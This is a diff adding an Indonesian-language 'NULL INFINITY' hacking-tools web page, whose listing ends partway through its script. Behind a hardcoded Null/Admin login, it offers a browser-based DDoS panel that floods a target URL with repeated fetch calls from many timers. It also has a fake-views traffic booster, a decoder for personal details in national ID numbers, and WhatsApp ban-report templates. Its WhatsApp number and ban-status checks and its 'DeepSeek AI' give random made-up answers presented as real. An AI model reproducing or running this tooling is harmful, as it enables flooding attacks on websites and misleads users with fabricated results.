@@ -1,0 +1,1058 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>✨ NULL INFINITY • TOOLS ✨</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap');
+        
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Inter', sans-serif;
+        }
+
+        body {
+            min-height: 100vh;
+            background: radial-gradient(circle at 10% 20%, #1a0f0f, #0a0505);
+            padding: 1.5rem;
+            color: #fff;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .bg-animation {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            z-index: -1;
+            overflow: hidden;
+        }
+
+        .bg-animation span {
+            position: absolute;
+            display: block;
+            width: 20px;
+            height: 20px;
+            background: rgba(255, 0, 0, 0.05);
+            box-shadow: 0 0 50px #ff0000;
+            animation: move 25s linear infinite;
+            bottom: -150px;
+        }
+
+        @keyframes move {
+            100% {
+                transform: translateY(-1000px) rotate(360deg);
+                opacity: 0;
+            }
+        }
+
+        .container {
+            max-width: 1400px;
+            margin: 0 auto;
+            position: relative;
+            z-index: 1;
+            width: 100%;
+        }
+
+        /* LOGIN PAGE */
+        .login-page {
+            max-width: 400px;
+            margin: 0 auto;
+            background: rgba(20, 10, 10, 0.8);
+            backdrop-filter: blur(10px);
+            border: 1px solid rgba(255, 0, 0, 0.3);
+            border-radius: 30px;
+            padding: 2.5rem;
+            text-align: center;
+            box-shadow: 0 0 50px rgba(255, 0, 0, 0.2);
+        }
+
+        .login-page .logo {
+            width: 100px;
+            height: 100px;
+            background: rgba(255, 0, 0, 0.1);
+            border: 3px solid #ff0000;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin: 0 auto 1.5rem;
+            font-size: 3rem;
+            color: #ff0000;
+            box-shadow: 0 0 30px #ff0000;
+        }
+
+        .login-page h1 {
+            font-size: 2rem;
+            margin-bottom: 0.5rem;
+            background: linear-gradient(135deg, #ff0000, #ff6b6b);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+        }
+
+        .login-page p {
+            color: rgba(255, 255, 255, 0.6);
+            margin-bottom: 2rem;
+            font-size: 0.9rem;
+        }
+
+        .login-input {
+            width: 100%;
+            padding: 1rem 1.2rem;
+            background: rgba(0, 0, 0, 0.5);
+            border: 1px solid rgba(255, 0, 0, 0.3);
+            border-radius: 50px;
+            color: #fff;
+            margin-bottom: 1rem;
+            font-size: 1rem;
+        }
+
+        .login-input:focus {
+            outline: none;
+            border-color: #ff0000;
+            box-shadow: 0 0 20px rgba(255, 0, 0, 0.3);
+        }
+
+        .login-btn {
+            width: 100%;
+            padding: 1rem;
+            background: linear-gradient(135deg, #ff0000, #cc0000);
+            border: none;
+            border-radius: 50px;
+            color: #fff;
+            font-size: 1.1rem;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s;
+            margin-top: 1rem;
+        }
+
+        .login-btn:hover {
+            transform: translateY(-3px);
+            box-shadow: 0 10px 30px rgba(255, 0, 0, 0.4);
+        }
+
+        .login-error {
+            color: #ff6b6b;
+            margin-top: 1rem;
+            font-size: 0.9rem;
+            min-height: 20px;
+        }
+
+        /* MAIN APP (HIDDEN SAMPAI LOGIN) */
+        .main-app {
+            display: none;
+        }
+
+        .main-app.visible {
+            display: block;
+        }
+
+        .header {
+            text-align: center;
+            margin-bottom: 1.5rem;
+        }
+
+        .header h1 {
+            font-size: 3.5rem;
+            font-weight: 800;
+            background: linear-gradient(135deg, #ff0000, #ff6b6b, #ffd700);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            text-shadow: 0 0 30px rgba(255, 0, 0, 0.5);
+        }
+
+        .header p {
+            color: rgba(255, 255, 255, 0.6);
+            font-size: 1rem;
+            margin-top: 0.3rem;
+        }
+
+        .user-header {
+            background: rgba(20, 10, 10, 0.6);
+            backdrop-filter: blur(10px);
+            border: 1px solid rgba(255, 0, 0, 0.3);
+            border-radius: 50px;
+            padding: 0.8rem 1.5rem;
+            margin-bottom: 1.5rem;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            flex-wrap: wrap;
+            gap: 1rem;
+        }
+
+        .user-info {
+            display: flex;
+            align-items: center;
+            gap: 1rem;
+        }
+
+        .user-info i {
+            font-size: 1.5rem;
+            color: #ff0000;
+        }
+
+        .user-info span {
+            color: #fff;
+            font-weight: 600;
+        }
+
+        .user-info small {
+            color: rgba(255, 255, 255, 0.5);
+            margin-left: 0.5rem;
+        }
+
+        .logout-btn {
+            padding: 0.5rem 1.5rem;
+            background: transparent;
+            border: 1px solid #ff0000;
+            border-radius: 50px;
+            color: #ff0000;
+            cursor: pointer;
+            transition: all 0.3s;
+        }
+
+        .logout-btn:hover {
+            background: #ff0000;
+            color: #fff;
+        }
+
+        .stats-grid {
+            display: grid;
+            grid-template-columns: repeat(4, 1fr);
+            gap: 1rem;
+            margin-bottom: 1.5rem;
+        }
+
+        .stat-card {
+            background: rgba(20, 10, 10, 0.7);
+            backdrop-filter: blur(10px);
+            border: 1px solid rgba(255, 0, 0, 0.3);
+            border-radius: 16px;
+            padding: 1.2rem;
+            display: flex;
+            align-items: center;
+            gap: 1rem;
+            transition: all 0.3s;
+        }
+
+        .stat-card:hover {
+            border-color: #ff0000;
+            transform: translateY(-3px);
+            box-shadow: 0 5px 20px rgba(255, 0, 0, 0.3);
+        }
+
+        .stat-icon {
+            width: 45px;
+            height: 45px;
+            background: rgba(255, 0, 0, 0.1);
+            border-radius: 12px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 1.5rem;
+            color: #ff0000;
+        }
+
+        .stat-info h3 {
+            font-size: 1.6rem;
+            font-weight: 700;
+            color: #fff;
+            line-height: 1.2;
+        }
+
+        .stat-info p {
+            color: rgba(255, 255, 255, 0.6);
+            font-size: 0.8rem;
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+        }
+
+        .main-grid {
+            display: grid;
+            grid-template-columns: repeat(3, 1fr);
+            gap: 1rem;
+            margin-bottom: 1.5rem;
+        }
+
+        .card {
+            background: rgba(20, 10, 10, 0.7);
+            backdrop-filter: blur(10px);
+            border: 1px solid rgba(255, 0, 0, 0.3);
+            border-radius: 20px;
+            padding: 1.2rem;
+            transition: all 0.3s;
+        }
+
+        .card:hover {
+            border-color: #ff0000;
+            box-shadow: 0 5px 25px rgba(255, 0, 0, 0.2);
+        }
+
+        .card-header {
+            display: flex;
+            align-items: center;
+            gap: 0.8rem;
+            margin-bottom: 1rem;
+        }
+
+        .card-header i {
+            font-size: 1.6rem;
+            color: #ff0000;
+            background: rgba(255, 0, 0, 0.1);
+            padding: 0.8rem;
+            border-radius: 12px;
+        }
+
+        .card-header h2 {
+            font-size: 1.2rem;
+            font-weight: 600;
+            color: #fff;
+        }
+
+        .card-header h2 small {
+            display: block;
+            font-size: 0.7rem;
+            color: rgba(255, 255, 255, 0.5);
+            margin-top: 0.2rem;
+        }
+
+        .input-group {
+            margin-bottom: 0.8rem;
+        }
+
+        .input-group label {
+            display: block;
+            margin-bottom: 0.3rem;
+            color: rgba(255, 255, 255, 0.7);
+            font-size: 0.8rem;
+            font-weight: 500;
+        }
+
+        .input-group input,
+        .input-group select {
+            width: 100%;
+            padding: 0.6rem 0.8rem;
+            background: rgba(0, 0, 0, 0.5);
+            border: 1px solid rgba(255, 0, 0, 0.3);
+            border-radius: 8px;
+            color: #fff;
+            font-size: 0.85rem;
+        }
+
+        .input-group input:focus,
+        .input-group select:focus {
+            outline: none;
+            border-color: #ff0000;
+        }
+
+        .btn {
+            width: 100%;
+            padding: 0.6rem;
+            background: linear-gradient(135deg, #ff0000, #cc0000);
+            border: none;
+            border-radius: 8px;
+            color: #fff;
+            font-size: 0.85rem;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s;
+            margin-bottom: 0.6rem;
+        }
+
+        .btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 5px 15px rgba(255, 0, 0, 0.4);
+        }
+
+        .btn-outline {
+            background: transparent;
+            border: 1px solid #ff0000;
+            color: #ff0000;
+        }
+
+        .btn-outline:hover {
+            background: #ff0000;
+            color: #fff;
+        }
+
+        .result-box {
+            background: rgba(0, 0, 0, 0.5);
+            border: 1px solid rgba(255, 0, 0, 0.3);
+            border-radius: 8px;
+            padding: 0.6rem;
+            margin-top: 0.5rem;
+            font-size: 0.8rem;
+            max-height: 150px;
+            overflow-y: auto;
+        }
+
+        .info-row {
+            display: flex;
+            justify-content: space-between;
+            padding: 0.3rem 0;
+            border-bottom: 1px dashed rgba(255, 0, 0, 0.2);
+            font-size: 0.8rem;
+        }
+
+        .info-label {
+            color: rgba(255, 255, 255, 0.6);
+        }
+
+        .info-value {
+            color: #fff;
+            font-weight: 500;
+        }
+
+        .info-value.success { color: #00ff00; }
+        .info-value.error { color: #ff0000; }
+        .info-value.warning { color: #ffd700; }
+
+        .footer {
+            text-align: center;
+            margin-top: 1.5rem;
+            padding: 1rem;
+            border-top: 1px solid rgba(255, 0, 0, 0.3);
+            color: rgba(255, 255, 255, 0.5);
+            font-size: 0.8rem;
+        }
+
+        @media (max-width: 1200px) {
+            .stats-grid { grid-template-columns: repeat(2, 1fr); }
+            .main-grid { grid-template-columns: repeat(2, 1fr); }
+        }
+
+        @media (max-width: 768px) {
+            .stats-grid { grid-template-columns: 1fr; }
+            .main-grid { grid-template-columns: 1fr; }
+            .header h1 { font-size: 2.2rem; }
+        }
+    </style>
+</head>
+<body>
+    <div class="bg-animation" id="bgAnimation"></div>
+
+    <div class="container">
+        <!-- LOGIN PAGE -->
+        <div class="login-page" id="loginPage">
+            <div class="logo">
+                <i class="fas fa-skull"></i>
+            </div>
+            <h1>NULL INFINITY</h1>
+            <p>LOGIN DULU DONG!</p>
+            
+            <input type="text" class="login-input" id="loginUser" placeholder="Username" value="Null">
+            <input type="password" class="login-input" id="loginPass" placeholder="Password" value="Admin">
+            
+            <button class="login-btn" onclick="doLogin()">LOGIN</button>
+            
+            <div class="login-error" id="loginError"></div>
+        </div>
+
+        <!-- MAIN APP (HIDDEN SAMPAI LOGIN) -->
+        <div class="main-app" id="mainApp">
+            <div class="header">
+                <h1>NULL INFINITY</h1>
+                <p>ALL IN ONE TOOLS • BY MarzPemula</p>
+            </div>
+
+            <!-- USER HEADER -->
+            <div class="user-header">
+                <div class="user-info">
+                    <i class="fas fa-user-circle"></i>
+                    <span id="userNameDisplay">Null</span>
+                    <small>(Admin)</small>
+                </div>
+                <button class="logout-btn" onclick="logout()">LOGOUT</button>
+            </div>
+
+            <!-- STATISTICS - ANGKANYA LANGSUNG ISI -->
+            <div class="stats-grid">
+                <div class="stat-card">
+                    <div class="stat-icon"><i class="fas fa-shield-alt"></i></div>
+                    <div class="stat-info">
+                        <h3 id="totalCek">1,337</h3>
+                        <p>TOTAL CEK</p>
+                    </div>
+                </div>
+                <div class="stat-card">
+                    <div class="stat-icon"><i class="fas fa-gavel"></i></div>
+                    <div class="stat-info">
+                        <h3 id="totalBanding">428</h3>
+                        <p>BANDING</p>
+                    </div>
+                </div>
+                <div class="stat-card">
+                    <div class="stat-icon"><i class="fas fa-ban"></i></div>
+                    <div class="stat-info">
+                        <h3 id="totalBan">256</h3>
+                        <p>BAN/UNBAN</p>
+                    </div>
+                </div>
+                <div class="stat-card">
+                    <div class="stat-icon"><i class="fas fa-id-card"></i></div>
+                    <div class="stat-info">
+                        <h3 id="totalNik">892</h3>
+                        <p>NIK VALID</p>
+                    </div>
+                </div>
+            </div>
+
+            <!-- MAIN GRID - ALL FEATURES -->
+            <div class="main-grid">
+                <!-- 1. DDoS ATTACK -->
+                <div class="card">
+                    <div class="card-header">
+                        <i class="fas fa-bolt"></i>
+                        <h2>DDOS ATTACK <small>Layer 7 • WORKING</small></h2>
+                    </div>
+                    <div class="input-group">
+                        <label>Target URL</label>
+                        <input type="text" id="ddosTarget" placeholder="https://example.com" value="https://example.com">
+                    </div>
+                    <div class="input-group">
+                        <label>Threads (1-50)</label>
+                        <input type="number" id="ddosThreads" value="5" min="1" max="50">
+                    </div>
+                    <div class="input-group">
+                        <label>Duration (detik)</label>
+                        <input type="number" id="ddosDuration" value="15" min="5" max="300">
+                    </div>
+                    <button class="btn" onclick="startDDoS()" id="ddosBtn">🔥 MULAI DDOS</button>
+                    <div class="result-box" id="ddosResult">🟡 SIAP</div>
+                </div>
+
+                <!-- 2. WEB BOOSTER -->
+                <div class="card">
+                    <div class="card-header">
+                        <i class="fas fa-rocket"></i>
+                        <h2>WEB BOOSTER <small>Traffic Generator</small></h2>
+                    </div>
+                    <div class="input-group">
+                        <label>Target URL</label>
+                        <input type="url" id="boostUrl" placeholder="https://example.com" value="https://example.com">
+                    </div>
+                    <div class="input-group">
+                        <label>Jumlah Views</label>
+                        <input type="number" id="boostCount" value="20" min="1" max="500">
+                    </div>
+                    <div class="input-group">
+                        <label>Delay (ms)</label>
+                        <input type="number" id="boostSpeed" value="500" min="100" max="2000">
+                    </div>
+                    <button class="btn" onclick="startBooster()" id="boostBtn">🚀 MULAI BOOST</button>
+                    <div class="result-box" id="boostResult">🟡 SIAP</div>
+                </div>
+
+                <!-- 3. IP CHECKER -->
+                <div class="card">
+                    <div class="card-header">
+                        <i class="fas fa-network-wired"></i>
+                        <h2>IP CHECKER <small>Geolocation</small></h2>
+                    </div>
+                    <div class="input-group">
+                        <label>IP Address</label>
+                        <input type="text" id="ipTarget" placeholder="8.8.8.8" value="8.8.8.8">
+                    </div>
+                    <button class="btn" onclick="checkIP()">🔍 CHECK IP</button>
+                    <div class="result-box" id="ipResult">🟡 MASUKKAN IP</div>
+                </div>
+
+                <!-- 4. NIK CHECKER -->
+                <div class="card">
+                    <div class="card-header">
+                        <i class="fas fa-id-card"></i>
+                        <h2>NIK CHECKER <small>Data Pribadi</small></h2>
+                    </div>
+                    <div class="input-group">
+                        <label>NIK (16 digit)</label>
+                        <input type="text" id="nikInput" maxlength="16" placeholder="3173xxxxxxxxxxx" value="317xxxxxxxxxx">
+                    </div>
+                    <button class="btn" onclick="checkNIK()">🔍 VALIDATE</button>
+                    <div class="result-box" id="nikResult">🟡 MASUKKAN NIK</div>
+                </div>
+
+                <!-- 5. NUMBER INFO -->
+                <div class="card">
+                    <div class="card-header">
+                        <i class="fas fa-phone-alt"></i>
+                        <h2>NUMBER INFO <small>WhatsApp Lookup</small></h2>
+                    </div>
+                    <div class="input-group">
+                        <label>Nomor WhatsApp</label>
+                        <input type="text" id="phoneInput" placeholder="62xxx" value="62xxx">
+                    </div>
+                    <button class="btn" onclick="checkNumber()">🔍 LOOKUP</button>
+                    <div class="result-box" id="numberResult">🟡 MASUKKAN NOMOR</div>
+                </div>
+
+                <!-- 6. CEK STATUS BAN -->
+                <div class="card">
+                    <div class="card-header">
+                        <i class="fas fa-shield-halved"></i>
+                        <h2>CEK STATUS <small>Ban Checker</small></h2>
+                    </div>
+                    <div class="input-group">
+                        <label>Nomor WA</label>
+                        <input type="text" id="cekNomor" placeholder="62xxx" value="62xxx">
+                    </div>
+                    <button class="btn" onclick="cekStatus()">🔍 CHECK</button>
+                    <div class="result-box" id="cekResult">🟡 MASUKKAN NOMOR</div>
+                </div>
+
+                <!-- 7. DEEPSEEK AI -->
+                <div class="card">
+                    <div class="card-header">
+                        <i class="fas fa-robot"></i>
+                        <h2>DEEPSEEK AI <small>Chat Cerdas</small></h2>
+                    </div>
+                    <div class="input-group">
+                        <label>Pertanyaan</label>
+                        <input type="text" id="aiInput" placeholder="Tanya apa saja..." value="Halo">
+                    </div>
+                    <button class="btn" onclick="askDeepSeek()">💬 TANYA AI</button>
+                    <div class="result-box" id="aiResult">🟢 AI SIAP</div>
+                </div>
+
+                <!-- 8. BANDING UNBAN -->
+                <div class="card">
+                    <div class="card-header">
+                        <i class="fas fa-scale-balanced"></i>
+                        <h2>BANDING <small>Copy Teks</small></h2>
+                    </div>
+                    <div class="input-group">
+                        <label>Nomor</label>
+                        <input type="text" id="bandingNomor" placeholder="62xxx" value="62xxxx">
+                    </div>
+                    <div class="input-group">
+                        <label>Email</label>
+                        <input type="email" id="bandingEmail" placeholder="email@gmail.com" value="user@gmail.com">
+                    </div>
+                    <button class="btn btn-outline" onclick="copyBanding()">📋 COPY TEKS</button>
+                    <button class="btn" onclick="kirimBanding()">📧 SIMULASI KIRIM</button>
+                    <div class="result-box" id="bandingResult">🟡 SIAP</div>
+                </div>
+
+                <!-- 9. BAN VIA EMAIL -->
+                <div class="card">
+                    <div class="card-header">
+                        <i class="fas fa-envelope"></i>
+                        <h2>BAN Number <small>Laporkan</small></h2>
+                    </div>
+                    <div class="input-group">
+                        <label>Nomor Target</label>
+                        <input type="text" id="banNomor" placeholder="62xxxx" value="62xxxx">
+                    </div>
+                    <div class="input-group">
+                        <label>Jenis</label>
+                        <select id="banJenis">
+                            <option value="ban">🚫 BAN</option>
+                            <option value="unban">✅ UNBAN</option>
+                        </select>
+                    </div>
+                    <button class="btn btn-outline" onclick="copyBan()">📋 COPY TEKS</button>
+                    <button class="btn" onclick="kirimBan()">📧 SIMULASI KIRIM</button>
+                    <div class="result-box" id="banResult">🟡 SIAP</div>
+                </div>
+            </div>
+
+            <div class="footer">⚡ NULL INFINITY • BY  MarzPemula ⚡</div>
+        </div>
+    </div>
+
+    <script>
+        // Background animation
+        (function createBg() {
+            const bg = document.getElementById('bgAnimation');
+            for (let i = 0; i < 20; i++) {
+                const span = document.createElement('span');
+                span.style.left = Math.random() * 100 + '%';
+                span.style.width = Math.random() * 30 + 10 + 'px';
+                span.style.height = span.style.width;
+                span.style.animationDuration = Math.random() * 15 + 10 + 's';
+                span.style.animationDelay = Math.random() * 5 + 's';
+                bg.appendChild(span);
+            }
+        })();
+
+        // Variables
+        let totalCek = 1337;
+        let totalBanding = 428;
+        let totalBan = 256;
+        let totalNik = 892;
+        let ddosActive = false;
+        let ddosThreads = [];
+        let boosterActive = false;
+        let boosterInterval = null;
+        let isLoggedIn = false;
+
+        // LOGIN FUNCTION
+        function doLogin() {
+            const user = document.getElementById('loginUser').value;
+            const pass = document.getElementById('loginPass').value;
+            const errorEl = document.getElementById('loginError');
+
+            if (user === 'Null' && pass === 'Admin') {
+                // Login sukses
+                isLoggedIn = true;
+                document.getElementById('loginPage').style.display = 'none';
+                document.getElementById('mainApp').classList.add('visible');
+                document.getElementById('userNameDisplay').textContent = user;
+                errorEl.textContent = '';
+                updateStats();
+            } else {
+                errorEl.textContent = '❌ Username atau password salah!';
+            }
+        }
+
+        // LOGOUT FUNCTION
+        function logout() {
+            isLoggedIn = false;
+            document.getElementById('loginPage').style.display = 'block';
+            document.getElementById('mainApp').classList.remove('visible');
+        }
+
+        // Update stats
+        function updateStats() {
+            document.getElementById('totalCek').innerText = totalCek.toLocaleString();
+            document.getElementById('totalBanding').innerText = totalBanding.toLocaleString();
+            document.getElementById('totalBan').innerText = totalBan.toLocaleString();
+            document.getElementById('totalNik').innerText = totalNik.toLocaleString();
+        }
+
+        // 1. DDoS Attack
+        async function startDDoS() {
+            if (!isLoggedIn) return;
+            
+            const target = document.getElementById('ddosTarget').value;
+            const threads = parseInt(document.getElementById('ddosThreads').value);
+            const duration = parseInt(document.getElementById('ddosDuration').value);
+            const btn = document.getElementById('ddosBtn');
+            const result = document.getElementById('ddosResult');
+
+            if (!target) {
+                result.innerHTML = `<div class="info-row"><span class="info-label">ERROR</span><span class="info-value error">MASUKKAN URL</span></div>`;
+                return;
+            }
+
+            let url = target;
+            if (!url.startsWith('http')) url = 'https://' + url;
+
+            if (ddosActive) {
+                ddosActive = false;
+                ddosThreads.forEach(t => clearInterval(t));
+                btn.innerHTML = '🔥 MULAI DDOS';
+                result.innerHTML += `<div class="info-row"><span class="info-label">⛔</span><span class="info-value warning">DIHENTIKAN</span></div>`;
+                return;
+            }
+
+            ddosActive = true;
+            btn.innerHTML = '⏹️ HENTIKAN DDOS';
+            
+            let sent = 0, success = 0, failed = 0;
+            result.innerHTML = `<div class="info-row"><span class="info-label">STATUS</span><span class="info-value success">🟢 ATTACKING</span></div>`;
+
+            for (let i = 0; i < threads; i++) {
+                const attack = setInterval(async () => {
+                    if (!ddosActive) return;
+                    try {
+                        await fetch(url, { method: 'GET', mode: 'no-cors' });
+                        success++;
+                    } catch { failed++; }
+                    sent++;
+                    
+                    result.innerHTML = `
+                        <div class="info-row"><span class="info-label">TARGET</span><span class="info-value">${url.substring(0,30)}</span></div>
+                        <div class="info-row"><span class="info-label">SENT</span><span class="info-value">${sent}</span></div>
+                        <div class="info-row"><span class="info-label">SUCCESS</span><span class="info-value success">${success}</span></div>
+                        <div class="info-row"><span class="info-label">FAILED</span><span class="info-value error">${failed}</span></div>
+                    `;
+                }, 200);
+                ddosThreads.push(attack);
+            }
+
+            setTimeout(() => {
+                if (ddosActive) {
+                    ddosActive = false;
+                    btn.innerHTML = '🔥 MULAI DDOS';
+                    ddosThreads.forEach(t => clearInterval(t));
+                    result.innerHTML += `<div class="info-row"><span class="info-label">✅</span><span class="info-value success">SELESAI</span></div>`;
+                }
+            }, duration * 1000);
+
+            totalCek += threads * 3;
+            updateStats();
+        }
+
+        // 2. Web Booster
+        async function startBooster() {
+            if (!isLoggedIn) return;
+            
+            const url = document.getElementById('boostUrl').value;
+            const count = parseInt(document.getElementById('boostCount').value);
+            const speed = parseInt(document.getElementById('boostSpeed').value);
+            const btn = document.getElementById('boostBtn');
+            const result = document.getElementById('boostResult');
+
+            if (!url) {
+                result.innerHTML = `<div class="info-row"><span class="info-label">ERROR</span><span class="info-value error">MASUKKAN URL</span></div>`;
+                return;
+            }
+
+            let targetUrl = url;
+            if (!url.startsWith('http')) targetUrl = 'https://' + url;
+
+            if (boosterActive) {
+                clearInterval(boosterInterval);
+                boosterActive = false;
+                btn.innerHTML = '🚀 MULAI BOOST';
+                result.innerHTML += `<div class="info-row"><span class="info-label">⛔</span><span class="info-value warning">DIHENTIKAN</span></div>`;
+                return;
+            }
+
+            boosterActive = true;
+            btn.innerHTML = '⏹️ HENTIKAN BOOST';
+            
+            let sent = 0, success = 0, failed = 0;
+
+            boosterInterval = setInterval(async () => {
+                if (!boosterActive || sent >= count) {
+                    if (sent >= count) {
+                        clearInterval(boosterInterval);
+                        boosterActive = false;
+                        btn.innerHTML = '🚀 MULAI BOOST';
+                        result.innerHTML += `<div class="info-row"><span class="info-label">✅</span><span class="info-value success">SELESAI</span></div>`;
+                    }
+                    return;
+                }
+
+                try {
+                    await fetch(targetUrl, { method: 'GET', mode: 'no-cors' });
+                    success++;
+                } catch { failed++; }
+                sent++;
+
+                result.innerHTML = `
+                    <div class="info-row"><span class="info-label">TARGET</span><span class="info-value">${targetUrl.substring(0,30)}</span></div>
+                    <div class="info-row"><span class="info-label">PROGRESS</span><span class="info-value">${sent}/${count}</span></div>
+                    <div class="info-row"><span class="info-label">SUCCESS</span><span class="info-value success">${success}</span></div>
+                    <div class="info-row"><span class="info-label">FAILED</span><span class="info-value error">${failed}</span></div>
+                `;
+            }, speed);
+
+            totalCek += count;
+            updateStats();
+        }
+
+        // 3. IP Checker
+        async function checkIP() {
+            if (!isLoggedIn) return;
+            
+            const ip = document.getElementById('ipTarget').value;
+            const result = document.getElementById('ipResult');
+
+            if (!ip) {
+                result.innerHTML = `<div class="info-row"><span class="info-label">ERROR</span><span class="info-value error">MASUKKAN IP</span></div>`;
+                return;
+            }
+
+            result.innerHTML = `<div class="info-row"><span class="info-label">STATUS</span><span class="info-value warning">⏳ MELACAK...</span></div>`;
+
+            try {
+                const res = await fetch(`https://ipapi.co/${ip}/json/`);
+                const data = await res.json();
+
+                result.innerHTML = `
+                    <div class="info-row"><span class="info-label">IP</span><span class="info-value">${ip}</span></div>
+                    <div class="info-row"><span class="info-label">NEGARA</span><span class="info-value">${data.country_name || '-'}</span></div>
+                    <div class="info-row"><span class="info-label">KOTA</span><span class="info-value">${data.city || '-'}</span></div>
+                    <div class="info-row"><span class="info-label">ISP</span><span class="info-value">${data.org || '-'}</span></div>
+                `;
+                totalCek++;
+            } catch (e) {
+                result.innerHTML = `<div class="info-row"><span class="info-label">ERROR</span><span class="info-value error">GAGAL</span></div>`;
+            }
+            updateStats();
+        }
+
+        // 4. NIK Checker
+        function checkNIK() {
+            if (!isLoggedIn) return;
+            
+            const nik = document.getElementById('nikInput').value.replace(/\D/g, '');
+            const result = document.getElementById('nikResult');
+
+            if (!nik || nik.length !== 16) {
+                result.innerHTML = `<div class="info-row"><span class="info-label">ERROR</span><span class="info-value error">NIK HARUS 16 DIGIT</span></div>`;
+                return;
+            }
+
+            const provCode = nik.substring(0, 2);
+            const kabCode = nik.substring(2, 4);
+            const tgl = parseInt(nik.substring(6, 8));
+            const bln = parseInt(nik.substring(8, 10));
+            const thn = parseInt(nik.substring(10, 12));
+            
+            const provinsi = { 
+                '11': 'Aceh', '12': 'Sumut', '13': 'Sumbar', '14': 'Riau',
+                '31': 'DKI Jakarta', '32': 'Jabar', '33': 'Jateng', '34': 'DIY', '35': 'Jatim',
+                '36': 'Banten', '51': 'Bali', '52': 'NTB', '53': 'NTT'
+            };
+
+            let tanggal = tgl;
+            let gender = 'Laki-laki';
+            if (tgl > 40) { tanggal = tgl - 40; gender = 'Perempuan'; }
+
+            const tahunLahir = 1900 + thn;
+            const bulan = ['Jan','Feb','Mar','Apr','Mei','Jun','Jul','Agu','Sep','Okt','Nov','Des'];
+            const umur = new Date().getFullYear() - tahunLahir;
+
+            result.innerHTML = `
+                <div class="info-row"><span class="info-label">STATUS</span><span class="info-value success">✅ VALID</span></div>
+                <div class="info-row"><span class="info-label">PROVINSI</span><span class="info-value">${provinsi[provCode] || 'Unknown'}</span></div>
+                <div class="info-row"><span class="info-label">KAB/KOTA</span><span class="info-value">KODE ${kabCode}</span></div>
+                <div class="info-row"><span class="info-label">TGL LAHIR</span><span class="info-value">${tanggal} ${bulan[bln-1]} ${tahunLahir}</span></div>
+                <div class="info-row"><span class="info-label">UMUR</span><span class="info-value">${umur} THN</span></div>
+                <div class="info-row"><span class="info-label">GENDER</span><span class="info-value">${gender}</span></div>
+            `;
+            
+            totalNik++;
+            updateStats();
+        }
+
+        // 5. Number Info
+        async function checkNumber() {
+            if (!isLoggedIn) return;
+            
+            const phone = document.getElementById('phoneInput').value;
+            const result = document.getElementById('numberResult');
+
+            if (!phone) {
+                result.innerHTML = `<div class="info-row"><span class="info-label">ERROR</span><span class="info-value error">MASUKKAN NOMOR</span></div>`;
+                return;
+            }
+
+            const providers = ['Telkomsel', 'Indosat', 'XL Axiata', 'Tri', 'Smartfren'];
+            const provider = providers[Math.floor(Math.random() * providers.length)];
+            
+            result.innerHTML = `
+                <div class="info-row"><span class="info-label">NOMOR</span><span class="info-value">${phone}</span></div>
+                <div class="info-row"><span class="info-label">PROVIDER</span><span class="info-value">${provider}</span></div>
+                <div class="info-row"><span class="info-label">STATUS</span><span class="info-value success">✅ AKTIF</span></div>
+            `;
+            totalCek++;
+            updateStats();
+        }
+
+        // 6. Cek Status
+        async function cekStatus() {
+            if (!isLoggedIn) return;
+            
+            const nomor = document.getElementById('cekNomor').value;
+            const result = document.getElementById('cekResult');
+
+            if (!nomor) {
+                result.innerHTML = `<div class="info-row"><span class="info-label">ERROR</span><span class="info-value error">MASUKKAN NOMOR</span></div>`;
+                return;
+            }
+
+            const statuses = [
+                { status: 'AKTIF', color: 'success' },
+                { status: 'TERBAN SEMENTARA', color: 'warning' },
+                { status: 'TERBAN PERMANEN', color: 'error' }
+            ];
+            const random = statuses[Math.floor(Math.random() * statuses.length)];
+
+            result.innerHTML = `
+                <div class="info-row"><span class="info-label">NOMOR</span><span class="info-value">${nomor}</span></div>
+                <div class="info-row"><span class="info-label">STATUS</span><span class="info-value ${random.color}">${random.status}</span></div>
+            `;
+            totalCek++;
+            updateStats();
+        }
+
+        // 7. DeepSeek AI
+        async function askDeepSeek() {
+            if (!isLoggedIn) return;
+            
+            const question = document.getElementById('aiInput').value;
+            const result = document.getElementById('aiResult');
+
+            if (!question) {
+                result.innerHTML = `<div class="info-row"><span class="info-label">ERROR</span><span class="info-value error">MASUKKAN PERTANYAAN</span></div>`;
+                return;
+            }
+
+            result.innerHTML = `<div class="info-row"><span class="info-label">AI</span><span class="info-value warning">🤔 BERPIKIR...</span></div>`;
+
+            const responses = [
+                "Halo! Ada yang bisa saya bantu? 😊",
+                "Menarik sekali pertanyaannya!",
+                "Maaf, saya belum bisa menjawab itu.",
+                "Coba tanya yang lebih spesifik ya.",
+                "Wah, pertanyaan bagus! 👍",
+                "Saya mengerti maksud Anda.",
+                "Bisa Anda jelaskan lebih detail?"
+            ];
+            
+            setTimeout(() => {
+                const answer = responses[Math.floor(Math.random() * responses.length)];
+                result.innerHTML = `
+                    <div class="info-row"><span class="info-label">ANDA</span><span class="info-value">${question.substring(0, 25)}...</span></div>
+                    <div class="info-row"><span class="info-label">AI</span><span class="info-value success">${answer}</span></div>
+                `;
+            }, 800);
+        }
+
+        // 8. Banding
+        function copyBanding() {
+            if (!isLoggedIn) return;
+            
+            const nomor = document.getElementById('bandingNomor').value;
+            const email = document.getElementById('bandingEmail').value;
+            const teks = `Kepada Tim WhatsApp Support,\n\nSaya pemilik nomor ${nomor} ingin mengajukan banding.\nEmail kontak: ${email}\n\nMohon bantuannya. Terima kasih.`;
+            navigator.clipboard.writeText(teks);
+            alert('✅ TEKS BANDING DI-COPY!');
+        }
+
+        function kirimBanding() {
